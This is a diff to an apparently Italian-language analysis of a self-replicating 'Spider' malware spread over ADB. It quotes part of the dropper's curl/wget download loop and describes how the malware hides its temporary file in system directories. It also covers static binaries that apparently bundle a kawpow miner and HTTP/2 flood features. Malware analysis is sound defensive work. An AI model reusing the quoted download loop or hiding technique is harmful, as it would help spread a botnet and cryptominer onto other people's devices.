@@ -25,6 +25,8 @@ for A in $AS; do curl -fsSL -m 90 $U.$A >$B || wget -qO- -T 90 $U.$A >$B || ucli
 
 Il nome nascosto del file temporaneo è `.s<PID>` nella prima directory scrivibile tra `/usr/bin`, `/usr/sbin`, `/bin`, `/sbin`, `/var/run`, `/dev`, `/var/tmp`, `/tmp`. La variabile d'ambiente `SPIDER_NAME=selfrep` è passata al programma.
 
+Lo script è in [adb_spider_installer.sh](adb_spider_installer.sh); sorgente C e stringhe in [decompiled/](decompiled/spider_x86_64_dffaa3b6.c) e [stringhe/](stringhe/spider_x86_64_stringhe.txt).
+
 ## 2. I binari
 
 Tutti: ELF statici, senza simboli; stessa funzionalità (stringhe `Spider-UA`, `kawpow selftest`, `PRI * HTTP/2.0`, `minecraft:brand` in tutti e 14).
